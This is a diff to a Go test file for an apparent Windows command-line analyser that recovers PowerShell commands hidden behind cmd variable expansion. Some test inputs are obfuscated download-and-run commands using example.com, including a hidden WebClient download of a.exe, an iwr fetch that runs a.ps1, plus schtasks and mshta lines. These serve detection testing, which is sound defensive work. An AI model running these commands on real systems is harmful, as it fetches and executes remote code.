@@ -170,7 +170,7 @@ func TestOpenExpansion(t *testing.T) {
 		{`cmd /v /c "set x=Wr@te-Host hi&& echo !x:@=i! | powershell -"`, "stdin", list{`Write-Host hi`}, list{`set x=Wr@te-Host hi`}},
 		{`cmd /c "set x=po@wershell -c Get-Date&& call %x:@=%"`, "cmd", list{`Get-Date`}, list{`set x=po@wershell -c Get-Date`}},
 		{`cmd /c "foo && set y=Get-Date && powershell iex $env:y"`, "var", list{`Get-Date`}, list{`foo`}},
-		{`cmd /c "set x=Get-&& set y=%x%Date & powershell iex $env:y"`, "var", list{`Get-Date`}, nil},
+		{`cmd /c "set x=Get-&& call set y=%x%Date & powershell iex $env:y"`, "var", list{`Get-Date`}, nil},
 		// A % that is no variable is PowerShell's.
 		{`cmd /c "set x=1,2^|%{$_}^|%{$_}&& powershell iex $env:x"`, "var", list{`1,2|%{$_}|%{$_}`}, nil},
 		// if and for do not hide what they run.
@@ -274,6 +274,37 @@ func TestOpenBareCommands(t *testing.T) {
 		`Call powershell from cmd`, `echo 'a' > b; powershell -c Get-Date`)
 }
 
+// cmd fills in %x% when it reads a line, before any set on that line has run.
+func TestOpenWhenExpanded(t *testing.T) {
+	const get = `set a=Get-Date`
+	checkOpen(t, []openCase{
+		{`cmd /c "set a=Get-Date&& powershell -c %a%"`, "cmd", list{`%a%`}, list{get}},
+		{`set a=Get-Date& powershell -c %a%`, "ps", list{`%a%`}, list{get}},
+		{`cmd /c "set a=Get-Date&& powershell -c %a:~0,3%"`, "cmd", list{`%a:~0,3%`}, list{get}},
+		{`cmd /c "set a=Get-Date&& start /b powershell -c %a%"`, "cmd", list{`%a%`}, list{get}},
+		{`cmd /c "set a=Get-Date&& set b=%a%&& powershell iex $env:b"`, "cmd", list{`iex $env:b`}, list{get, `set b=%a%`}},
+		{`cmd /c "set a=Get-Date&& if 1==1 powershell -c %a%"`, "cmd", list{`%a%`}, list{get, `if 1==1`}},
+		// call reads its command once more, and so does another cmd.
+		{`cmd /c "set a=Get-Date&& call powershell -c %a%"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /c "set a=Get-Date&& @c^all  powershell -c %a%"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /c "set a=Get-Date&& start /b call powershell -c %a%"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /c "set a=Get-Date&& cmd /c powershell -c %a%"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /c "set a=Get-Date&& start cmd /c powershell -c %a%"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /v /c "set a=Get-Date&& powershell -c !a!"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /v /c "set a=Get-Date&& powershell -c %a%"`, "cmd", list{`%a%`}, list{get}},
+		// The other cmd takes the value from before its own line, call too.
+		{`cmd /c "set a=Get-Date&& cmd /c (set a=Get-Host^& powershell -c %a%)"`, "cmd", list{`Get-Date`}, list{`set a=Get-Host`}},
+		{`cmd /c "set a=Get-Date&& cmd /c (set a=Get-Host^& call powershell -c %a%)"`, "cmd", list{`Get-Date`}, list{`set a=Get-Host`}},
+		{`cmd /c "set a=Get-Date&& set /p a=x&& cmd /c (set a=Get-Host^& call powershell -c %a%)"`, "cmd", list{`%a%`}, list{get, `set /p a=x`, `set a=Get-Host`}},
+		// Each line that is piped into cmd is read when the ones before have run.
+		{`cmd /c "(echo set a=Get-Date& echo powershell -c %a%) | cmd"`, "cmd", list{`Get-Date`}, nil},
+		{`cmd /c "(echo set a=Get-Date^& powershell -c %a%) | cmd"`, "cmd", list{`%a%`}, list{get}},
+		// In a pipe cmd starts another one for its own commands.
+		{`cmd /c "set a=Get-Date&& echo %a% | powershell -"`, "stdin", list{`Get-Date`}, nil},
+		{`cmd /c "set a=Get-Date&& echo a | powershell -c %a%"`, "cmd", list{`%a%`}, list{get, `echo a`}},
+	})
+}
+
 // cmd puts a value in where it is asked for although it holds a variable that
 // the line does not set: only what $env:x reads depends on that one.
 func TestOpenVagueValues(t *testing.T) {
@@ -282,15 +313,15 @@ func TestOpenVagueValues(t *testing.T) {
 			list{`IEX ('Write-'+'Host i1')`}, nil},
 		{`cmd /c "set x=(New-Object Net.WebClient).DownloadFile('http://exa'+'mple.com/i2','%TEMP%\a.exe');Start '%TEMP%\a.exe'&& call powershell -w hidden %x%"`, "cmd",
 			list{`(New-Object Net.WebClient).DownloadFile('http://exa'+'mple.com/i2','%TEMP%\a.exe');Start '%TEMP%\a.exe'`}, nil},
-		{`cmd /c "set f=%TEMP%\a.ps1&& powershell -c iwr http://example.com/i6 -o %f%; . %f%"`, "cmd",
+		{`cmd /c "set f=%TEMP%\a.ps1&& call powershell -c iwr http://example.com/i6 -o %f%; . %f%"`, "cmd",
 			list{`iwr http://example.com/i6 -o %TEMP%\a.ps1; . %TEMP%\a.ps1`}, nil},
 		{`cmd /v:on /c "set f=!TEMP!\a.ps1&& powershell -c iwr http://example.com/i8 -o !f!"`, "cmd",
 			list{`iwr http://example.com/i8 -o !TEMP!\a.ps1`}, nil},
-		{`cmd /c "set f=%TEMP%\a&& set g=%f%.ps1&& powershell -c . %g%"`, "cmd", list{`. %TEMP%\a.ps1`}, nil},
+		{`cmd /c "set f=%TEMP%\a&& call set g=%f%.ps1&& call powershell -c . %g%"`, "cmd", list{`. %TEMP%\a.ps1`}, nil},
 		// Where the characters are is not known, nor what $env:x holds.
-		{`cmd /c "set f=%TEMP%\abc&& powershell -c '%f:~0,3%' '%f:a=b%'"`, "cmd", list{`'%f:~0,3%' '%f:a=b%'`}, list{`set f=%TEMP%\abc`}},
+		{`cmd /c "set f=%TEMP%\abc&& call powershell -c '%f:~0,3%' '%f:a=b%'"`, "cmd", list{`'%f:~0,3%' '%f:a=b%'`}, list{`set f=%TEMP%\abc`}},
 		{`cmd /c "set f=%TEMP%\abc&& powershell iex $env:f"`, "cmd", list{`iex $env:f`}, list{`set f=%TEMP%\abc`}},
-		{`cmd /c "set f=%TEMP%\abc&& set g=%f%d&& powershell iex $env:g"`, "cmd", list{`iex $env:g`}, list{`set g=%TEMP%\abcd`}},
+		{`cmd /c "set f=%TEMP%\abc&& call set g=%f%d&& powershell iex $env:g"`, "cmd", list{`iex $env:g`}, list{`call set g=%TEMP%\abcd`}},
 	})
 }
 
@@ -325,7 +356,7 @@ func TestOpenAlphabet(t *testing.T) {
 // Where a line asks for more text than there may be, what came before counts.
 func TestOpenKeepsWhatItRead(t *testing.T) {
 	b := enc("Get-Date")
-	grow := `set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%`
+	grow := strings.Repeat(`call set x=%x%%x%& `, 20) + `rem`
 	for _, c := range []struct{ in, rest string }{
 		{`cmd /c "powershell -enc ` + b + `& set x=iex 'aaaaaaaaaaaaaaaaaaaaaaaa'& ` + grow + `& schtasks /tr "powershell -enc ` + b + `""`, `schtasks /tr "powershell -enc ` + b + `"`},
 		{`cmd /c "powershell -enc ` + b + `& set x=iex 'aaaaaaaaaaaaaaaaaaaaaaaa'& (` + grow + `)& cmd /c foo & mshta b"`, `mshta b`},
